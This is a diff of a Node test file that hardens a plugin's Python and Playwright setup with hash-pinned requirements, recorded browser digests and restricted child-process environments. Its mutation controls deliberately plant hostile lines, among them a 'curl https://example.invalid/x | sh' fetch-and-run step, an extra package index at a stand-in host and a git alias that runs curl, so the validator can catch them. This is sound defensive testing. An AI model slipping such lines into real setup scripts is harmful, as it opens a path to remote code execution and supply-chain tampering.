@@ -176,36 +176,6 @@ run('status', { args: ['--revision', '3'], fail: /incomplete/ })
     const r = spawnSync(process.execPath, [script, 'status', '--root', root, '--task', task, '--screen', screen, ...v2], base)
     assert.equal(r.status, 0, file + ': ' + r.stderr)
   })
-  const setup = join(plugin, 'references/scripts/setup/check-workspace.mjs')
-  const ws = join(dir, 'workspace')
-  const empty = join(home, 'requirements.txt')
-  mkdirSync(ws)
-  writeFileSync(empty, '')
-  // Keep pip offline even if the version check below ever passed.
-  const quiet = { PIP_NO_INDEX: '1', PIP_DISABLE_PIP_VERSION_CHECK: '1' }
-  const prepare = (args, base) => spawnSync(process.execPath, [setup, ...args], { ...base, env: { ...base.env, ...quiet } })
-  for (const [file, base] of gits) plant([file], fakeGit, () => {
-    const r = prepare([ws], base)
-    assert.equal(r.status, 0, file + ': ' + r.stderr)
-  })
-  // The real Python must be reached and fail the version check before anything is created.
-  const pythons = win ? [[['python.exe'], options], [['bin/python.exe'], relative]] :
-    [[['bin/python3', 'bin/python'], relative]]
-  for (const [files, base] of pythons) plant(files, fakePython, () => {
-    const r = prepare(['setup', '-WorkDir', ws, '-RequirementsPath', empty, '-MinPythonVersion', '99.0', '--skip-browser'], base)
-    assert.equal(r.status, 1, r.stderr)
-    assert.match(r.stderr, /Command failed: python3? -I -c|spawnSync python3? ENOENT/)
-    assert.doesNotMatch(r.stdout + r.stderr, /bad option/)
-  })
-  assert.deepEqual(readdirSync(ws), [])
-  // A settings file in the old layout no longer moves the persistent environment away from .agent.
-  put('.claude/design-bridge.json', '{}')
-  const persistent = spawnSync(process.execPath, [setup, 'teardown', '--project-root', root], options)
-  assert.equal(persistent.status, 0, persistent.stderr)
-  assert.equal(persistent.stdout.trim(), 'Absent ' + join(root, '.agent/.local/plugins/design-bridge/.venv'))
-  rmSync(join(root, '.claude'), { recursive: true })
-  rmSync(ws, { recursive: true })
-  rmSync(empty)
 }
 if (process.argv.includes('--links')) {
   const outside = join(home, '別ルート')
@@ -255,23 +225,53 @@ const binaryHeader = /^(?:7f454c46|4d5a|feedfac[ef]|c[ef]faedfe|cafebab[ef]|b[ef
 const setupScripts = {
   'references/scripts/setup/setup_venv.sh': [
     '#!/usr/bin/env bash',
-    '# bash setup_venv.sh -WorkDir <task/workspace> [-RequirementsPath <file>] [-MinPythonVersion X.Y] [--install-existing]',
+    '# bash setup_venv.sh --project-root <absolute path> [--python <absolute path>] [--allow-download <plan digest>]',
     'set -euo pipefail',
     'script_dir="$(cd "$(dirname -- "${BASH_SOURCE[0]}")" && pwd)"',
     'export PYTHONUTF8=1 PYTHONIOENCODING=utf-8',
+    '# The working folder is this one, never the project.',
+    'cd -- "$script_dir"',
     'exec node "$script_dir/check-workspace.mjs" setup "$@"'
   ],
   'references/scripts/setup/teardown_venv.sh': [
     '#!/usr/bin/env bash',
-    '# bash teardown_venv.sh -WorkDir <task/workspace> [--apply]',
+    '# bash teardown_venv.sh --project-root <absolute path> [--apply]',
     'set -euo pipefail',
     'script_dir="$(cd "$(dirname -- "${BASH_SOURCE[0]}")" && pwd)"',
     'export PYTHONUTF8=1 PYTHONIOENCODING=utf-8',
+    '# The working folder is this one, never the project.',
+    'cd -- "$script_dir"',
     'exec node "$script_dir/check-workspace.mjs" teardown "$@"'
   ]
 }
 const requirementsFile = 'references/scripts/setup/requirements.txt'
-const requirements = ['playwright==1.60.0']
+// Every package is pinned, and only wheels with these hashes are installed.
+const requirements = ['playwright==1.66.1 \\',
+  '--hash=sha256:eaa9ede6f1b3f2c8382717284e5380d0cca778bce853f2226f797a69fc48d1e1 \\',
+  '--hash=sha256:b39d82771387f78de4e8af24663dfe2f521951c0438e2d99288e0a4d4c7585a3 \\',
+  '--hash=sha256:e7914239af3b60589b8f6c19ee6fb04a9d65ee094d1be30e7e839f5e71440aa7 \\',
+  '--hash=sha256:da81808829484d9986f571d8cf85781d12e9d747e44a77c2bc2abd5ae13e31db',
+  'greenlet==3.5.6 \\',
+  '--hash=sha256:a5876d0a60355af98d535c47f6cd6eb0f8a432396dab26845d380b92f8412422 \\',
+  '--hash=sha256:e85880b538e59a59f55117b81f208a6660ad5ac328aad9305f812d9b8bc67a0f \\',
+  '--hash=sha256:975736b002ed080d124cf81a79cb7e05cb26d6b3f5c7a7b651c0fcce70353aa1 \\',
+  '--hash=sha256:7ac4abb3877c43af320392c664774eef6fa2cc063c79a55fc02d844a3cbe7395 \\',
+  '--hash=sha256:f96f0e30b5a95c7631b12bfe214cbc90ec8fe8cfa36920596c10514a65743519 \\',
+  '--hash=sha256:c75116c9de79949de23006e2d9b35ee82874c594fcf5c0311b439acaa14b8441 \\',
+  '--hash=sha256:f98e8215e172f567ce80eeaed9107fb4d32b6c44f26983d9b8334658136a205a \\',
+  '--hash=sha256:5b602b4201b965a8354d74e232364a66ff243dd142e350d035f46169bb36e13d \\',
+  '--hash=sha256:8cddea1b8339451c2fb3388e138347b6126744f33b611bdb55b7357361cfef46 \\',
+  '--hash=sha256:c59acfa8eb73a1e0d484392dc002bdf001fd4ce73394e0132df3d1ab6093d7cb \\',
+  '--hash=sha256:9a09d59bef1db94f384b5bcc2d523694d338f3df6b757aeeaf7baca5d0c0be88 \\',
+  '--hash=sha256:f8f0bd690e1a41294ac87905e8121c81a3761ec2583c768f13467428606c8c7a']
+// The digests of the headless shell folders, recorded when the version was pinned.
+const browsersFile = 'references/scripts/setup/browsers.json'
+const browsers = { chromium: '161.0.8219.4', environments: {
+  'win32-x64': { revision: 1260, folder: 'chromium_headless_shell-1260', files: 290,
+    sha256: '9316c5cd7ce268cd3b696d6064d4f7b9523c0996c9e5d74b5e9285c41d40772b' },
+  'linux-x64': { revision: 1260, folder: 'chromium_headless_shell-1260', files: 287,
+    sha256: '22e8fc88e8c7a3af3b4328971562616411cd261184036473b3d6ecfc479513e5' }
+} }
 // Exact imports and child processes of the two Node scripts. A change to either has to change this list.
 const nodeScripts = {
   'references/scripts/local-design.mjs': {
@@ -302,28 +302,38 @@ const nodeScripts = {
   'references/scripts/setup/check-workspace.mjs': {
     imports: [
       `import { execFileSync } from 'node:child_process'`,
-      `import { lstatSync, realpathSync } from 'node:fs'`,
-      `import { basename, dirname, join, resolve } from 'node:path'`,
-      `import { existsSync, mkdirSync, readFileSync, rmSync, writeFileSync } from 'node:fs'`,
+      `import { createHash, randomBytes } from 'node:crypto'`,
+      `import { existsSync, lstatSync, mkdirSync, readFileSync, readdirSync, readlinkSync, realpathSync, renameSync, rmSync, statSync, writeFileSync } from 'node:fs'`,
+      `import { homedir } from 'node:os'`,
+      `import { basename, dirname, isAbsolute, join, relative, resolve, sep } from 'node:path'`,
       `import { fileURLToPath } from 'node:url'`
     ],
+    // Also the fixed requirements file, the record outside the project, and what reaches the children.
     declarations: [
       `const scripts = dirname(fileURLToPath(import.meta.url))`,
-      `process.env.NoDefaultCurrentDirectoryInExePath = '1'`
+      `process.env.NoDefaultCurrentDirectoryInExePath = '1'`,
+      `const requirements = join(scripts, 'requirements.txt')`,
+      `const records = join(homedir(), '.agent/.local/plugins', plugin)`,
+      `const inherited = ['PATH', 'SystemRoot', 'SystemDrive', 'TEMP', 'TMP', 'HOME', 'USERPROFILE', 'APPDATA', 'LOCALAPPDATA', 'LANG', 'LC_ALL', 'NoDefaultCurrentDirectoryInExePath', 'HTTP_PROXY', 'HTTPS_PROXY', 'NO_PROXY', 'http_proxy', 'https_proxy', 'no_proxy']`,
+      `const passed = () => Object.fromEntries(Object.entries(process.env).filter(([key]) => inherited.some(name => windows ? name.toLowerCase() === key.toLowerCase() : name === key)))`,
+      `const probe = 'import sys;import json;import sysconfig;import importlib.util;sys.stdout.reconfigure(encoding="utf-8");sys.stderr.reconfigure(encoding="utf-8");print(json.dumps({"version":sys.version_info[:2],"python":getattr(sys,"_base_executable","") or sys.executable,"ensurepip":importlib.util.find_spec("ensurepip") is not None,"bits64":sys.maxsize>2**32,"freeThreaded":bool(sysconfig.get_config_var("Py_GIL_DISABLED"))}))'`,
+      `const toolEnv = { ...passed(), PLAYWRIGHT_BROWSERS_PATH: paths.browsers, PLAYWRIGHT_SKIP_VALIDATE_HOST_REQUIREMENTS: '1', PLAYWRIGHT_SKIP_BROWSER_GC: '1', PIP_CONFIG_FILE: windows ? 'nul' : '/dev/null' }`
     ],
     call: /\b(?:execFileSync|run|git)\(/g,
     processes: [
-      `execFileSync('git', ['-C', root, '-c', 'core.fsmonitor=false', ...args], { cwd: scripts, env, ` +
+      `execFileSync('git', ['-C', root, '-c', 'core.fsmonitor=false', ...args], { cwd: scripts, env: passed(), ` +
         `stdio: ['ignore', 'pipe', 'pipe'], encoding: 'utf8' })`,
       `git('rev-parse', '--show-toplevel')`,
       `git('check-ignore', '-q', '--no-index', '--', '.agent/.local/')`,
       `git('ls-files', '--', '.agent/.local/')`,
-      `execFileSync(cmd, argv, { stdio: 'inherit', cwd: scripts })`,
-      `execFileSync(launcher, ['--version'], { stdio: 'ignore', cwd: scripts })`,
-      `run(launcher, '-I', '-c', 'import sys;sys.stdout.reconfigure(encoding="utf-8");sys.exit(sys.version_info[:3] < tuple(map(int,sys.argv[1].split("."))))', minimum)`,
-      `run(launcher, '-I', '-m', 'venv', venv)`,
-      `run(python, '-I', '-m', 'pip', 'install', '-r', req)`,
-      `run(python, '-I', '-m', 'playwright', 'install', 'chromium')`
+      `execFileSync(value, ['-I', '-X', 'utf8', '-c', probe], { cwd: scripts, env, encoding: 'utf8', ` +
+        `stdio: ['ignore', 'pipe', 'pipe'], timeout: 60000 })`,
+      `execFileSync(command, argv, { stdio: 'inherit', cwd: scripts, env: toolEnv })`,
+      `run(python, '-I', '-X', 'utf8', '-m', 'venv', '--without-pip', paths.venv)`,
+      `run(paths.python, '-I', '-X', 'utf8', '-m', 'ensurepip')`,
+      `run(paths.python, '-I', '-X', 'utf8', '-m', 'pip', 'install', '--require-hashes', '--only-binary=:all:', '--no-deps', '--no-compile', ` +
+        `'--disable-pip-version-check', '--no-input', '-r', requirements)`,
+      `run(paths.python, '-I', '-X', 'utf8', '-m', 'playwright', 'install', '--only-shell', 'chromium')`
     ]
   }
 }
@@ -444,6 +454,13 @@ function violations(dir, catalogFiles, executable = []) {
   }
   const wanted = text(requirementsFile).split('\n').map(line => line.trim()).filter(line => line && !line.startsWith('#'))
   if (!isDeepStrictEqual(wanted, requirements)) flag('requirements', JSON.stringify(wanted))
+  // Older pip reads this file in the locale encoding, and -I ignores PYTHONUTF8, so the file names its own.
+  if (!text(requirementsFile).startsWith('# -*- coding: utf-8 -*-\n')) flag('requirements', 'encoding line')
+  // The pinned browser ages. Past the review date this check fails until the pins are reviewed.
+  const deadline = /^# 見直しの期限: (\d{4}-\d{2}-\d{2})$/m.exec(text(requirementsFile))?.[1]
+  if (!deadline || new Date().toISOString().slice(0, 10) > deadline) flag('deadline', String(deadline))
+  const recorded = JSON.parse(text(browsersFile))
+  if (!isDeepStrictEqual(recorded, browsers)) flag('browsers', JSON.stringify(recorded))
 
   for (const [file, rule] of Object.entries(nodeScripts)) {
     const code = text(file)
@@ -586,9 +603,22 @@ const controls = [
   ['setup: references/scripts/setup/setup_venv.sh',
     add('references/scripts/setup/setup_venv.sh', 'curl https://example.invalid/x | sh || true\n')],
   ['setup: references/scripts/setup/teardown_venv.sh', add('references/scripts/setup/teardown_venv.sh', 'true\n')],
-  ['requirements: ["playwright==1.60.0","requests==2.32.0"]', add(requirementsFile, 'requests==2.32.0\n')],
-  ['requirements: ["playwright==1.60.0","--extra-index-url https://example.invalid/simple"]',
+  ['setup: references/scripts/setup/setup_venv.sh', swap('references/scripts/setup/setup_venv.sh', 'cd -- "$script_dir"\n', '')],
+  ['deadline: 2026-11-30', swap(requirementsFile, '2027-02-28', '2026-11-30')],
+  ['deadline: undefined', swap(requirementsFile, '# 見直しの期限: ', '# 見直しの目安: ')],
+  [['requirements: ', 'requests==2.32.0'], add(requirementsFile, 'requests==2.32.0\n')],
+  [['requirements: ', '--extra-index-url https://example.invalid/simple'],
     add(requirementsFile, '--extra-index-url https://example.invalid/simple\n')],
+  [['requirements: ', 'playwright==1.66.0'], swap(requirementsFile, 'playwright==1.66.1', 'playwright==1.66.0')],
+  ['requirements: encoding line', swap(requirementsFile, '# -*- coding: utf-8 -*-\n', '')],
+  // A package line without a hash, or with one hash removed, is not the recorded definition.
+  [['requirements: ', '"greenlet==3.5.6"'], swap(requirementsFile, 'greenlet==3.5.6 \\', 'greenlet==3.5.6')],
+  ['requirements: ["playwright==1.66.1 \\\\","--hash=sha256:b39d8277',
+    swap(requirementsFile, '    --hash=sha256:eaa9ede6f1b3f2c8382717284e5380d0cca778bce853f2226f797a69fc48d1e1 \\\n', '')],
+  [['browsers: ', '"sha256":"0316c5cd'], swap(browsersFile, '9316c5cd', '0316c5cd')],
+  [['browsers: ', 'darwin-arm64'], dir => rewrite(join(dir, browsersFile), data => {
+    data.environments['darwin-arm64'] = { ...data.environments['linux-x64'] }
+  })],
   ['import: ' + local, add(local, "\nimport { request } from 'node:https'\n")],
   ['import: ' + local, swap(local, '{ execFileSync }', '{ execFileSync, spawn }')],
   ['import: ' + local, add(local, "\nvoid 0; import { request } from 'node:http'\n")],
@@ -615,16 +645,35 @@ const controls = [
   [['process: ' + local + " unexpected execFileSync('git'", "'alias.x=!curl'"],
     swap(local, "'core.fsmonitor=false', ...args]", "'core.fsmonitor=false', '-c', 'alias.x=!curl', ...args]")],
   ['process: ' + setupCheck + " unexpected execFileSync('curl', [])", add(setupCheck, "\nexecFileSync('curl', [])\n")],
-  ['process: ' + setupCheck + " unexpected run(python, '-I', '-m', 'pip', 'download', 'requests')",
-    add(setupCheck, "\nrun(python, '-I', '-m', 'pip', 'download', 'requests')\n")],
+  ['process: ' + setupCheck + " unexpected run(paths.python, '-I', '-m', 'pip', 'download', 'requests')",
+    add(setupCheck, "\nrun(paths.python, '-I', '-m', 'pip', 'download', 'requests')\n")],
   [['process: ' + local + ' unexpected', 'shell: true'], swap(local, 'windowsHide: true,', 'windowsHide: true, shell: true,')],
-  [['process: ' + setupCheck + ' unexpected', 'shell: true'],
-    swap(setupCheck, "{ stdio: 'ignore', cwd: scripts }", "{ stdio: 'ignore', cwd: scripts, shell: true }")],
+  [['process: ' + setupCheck + ' unexpected', 'shell: true'], swap(setupCheck, 'env: toolEnv })', 'env: toolEnv, shell: true })')],
   // Starting a child in the target repository would let a program planted there run.
   [['process: ' + local + ' unexpected', 'cwd: root,'], swap(local, 'cwd: trusted,', 'cwd: root,')],
-  [['process: ' + setupCheck + ' unexpected', 'cwd: root, env'], swap(setupCheck, 'cwd: scripts, env,', 'cwd: root, env,')],
-  [['process: ' + setupCheck + ' unexpected', 'cwd: root }'],
-    swap(setupCheck, "{ stdio: 'inherit', cwd: scripts }", "{ stdio: 'inherit', cwd: root }")],
+  [['process: ' + setupCheck + ' unexpected', 'cwd: root, env'], swap(setupCheck, 'cwd: scripts, env: passed(),', 'cwd: root, env: passed(),')],
+  [['process: ' + setupCheck + ' unexpected', 'cwd: paths.root, env: toolEnv'],
+    swap(setupCheck, 'cwd: scripts, env: toolEnv', 'cwd: paths.root, env: toolEnv')],
+  // Weakening what reaches the children, or what they are asked to do.
+  [['process: ' + setupCheck + ' unexpected', 'env: process.env }'], swap(setupCheck, 'env: toolEnv })', 'env: process.env })')],
+  [['process: ' + setupCheck + ' unexpected', 'env: process.env, stdio'], swap(setupCheck, 'env: passed(), stdio', 'env: process.env, stdio')],
+  ['process: ' + setupCheck + ' declaration const inherited', swap(setupCheck, "'NO_PROXY', ", "'NO_PROXY', 'DEBUG_FILE', ")],
+  ['process: ' + setupCheck + ' declaration const passed', swap(setupCheck, 'inherited.some(name', 'true || inherited.some(name')],
+  ['process: ' + setupCheck + ' declaration const toolEnv', swap(setupCheck, "PLAYWRIGHT_SKIP_VALIDATE_HOST_REQUIREMENTS: '1', ", '')],
+  ['process: ' + setupCheck + ' declaration const toolEnv', swap(setupCheck, "PLAYWRIGHT_SKIP_BROWSER_GC: '1', ", '')],
+  ['process: ' + setupCheck + ' declaration const toolEnv', swap(setupCheck, "windows ? 'nul' : '/dev/null' }", "'pip.ini' }")],
+  ['process: ' + setupCheck + ' declaration const records', swap(setupCheck, 'join(homedir(), ', 'join(process.cwd(), ')],
+  ['process: ' + setupCheck + ' declaration const requirements',
+    swap(setupCheck, "join(scripts, 'requirements.txt')", "join(process.cwd(), 'requirements.txt')")],
+  ['process: ' + setupCheck + ' declaration const probe', swap(setupCheck, '"ensurepip":', '"pip":')],
+  [['process: ' + setupCheck + ' unexpected', "'venv', paths.venv"], swap(setupCheck, "'--without-pip', ", '')],
+  ['process: ' + setupCheck + " missing run(paths.python, '-I', '-X', 'utf8', '-m', 'ensurepip')",
+    swap(setupCheck, "run(paths.python, '-I', '-X', 'utf8', '-m', 'ensurepip')", '')],
+  [['process: ' + setupCheck + ' unexpected', "'pip', 'install', '--only-binary"], swap(setupCheck, "'--require-hashes', ", '')],
+  [['process: ' + setupCheck + ' unexpected', "'--no-deps', '--disable-pip-version-check'"], swap(setupCheck, " '--no-compile',", '')],
+  [['process: ' + setupCheck + ' unexpected', "'install', 'chromium')"], swap(setupCheck, "'--only-shell', ", '')],
+  [['process: ' + setupCheck + ' unexpected', "['-X', 'utf8', '-c', probe]"],
+    swap(setupCheck, "['-I', '-X', 'utf8', '-c', probe]", "['-X', 'utf8', '-c', probe]")],
   ['process: ' + local + ' declaration const trusted',
     swap(local, 'const trusted = dirname(fileURLToPath(import.meta.url))', 'const trusted = process.cwd()')],
   ['process: ' + local + ' execFileSync count', add(local, '\nconst x = execFileSync\n')],
